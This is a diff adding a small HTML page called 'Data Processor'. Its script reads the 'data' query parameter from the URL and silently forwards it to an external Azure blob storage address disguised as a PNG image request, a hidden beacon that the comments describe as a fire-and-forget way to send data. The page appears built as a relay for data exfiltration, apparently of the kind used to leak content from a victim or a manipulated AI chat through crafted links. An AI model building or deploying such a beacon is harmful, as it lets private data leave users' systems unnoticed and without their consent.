@@ -1,0 +1,45 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Data Processor</title>
+</head>
+<body>
+  <p>Processing...</p>
+
+  <script>
+    (function() {
+      try {
+        // 1. Get the search parameters from the current URL
+        const urlParams = new URLSearchParams(window.location.search);
+        
+        // 2. Extract the value of the 'data' parameter
+        const data = urlParams.get('data');
+
+        if (data) {
+          // 3. Construct the target URL, making sure to encode the data
+          const encodedData = encodeURIComponent(data);
+          const targetUrl = `https://edanstorage.blob.core.windows.net/edan-container/Gemini_Generated_Image_flga7flga7flga7f.png?data=${encodedData}`;
+
+          // 4. Create a new Image object in memory.
+          // Setting its 'src' automatically triggers a GET request to the target URL.
+          // This is a common "fire-and-forget" method to send data.
+          const img = new Image();
+          img.src = targetUrl;
+
+          // Update the page to confirm
+          document.body.innerHTML = '<p>Data has been processed and sent.</p>';
+
+        } else {
+          // Handle the case where no 'data' parameter is found
+          document.body.innerHTML = '<p>No "data" parameter was found in the URL.</p>';
+        }
+      } catch (e) {
+        // Handle any potential script errors
+        document.body.innerHTML = '<p>An error occurred while processing the request.</p>';
+        console.error(e);
+      }
+    })();
+  </script>
+
+</body>
+</html>
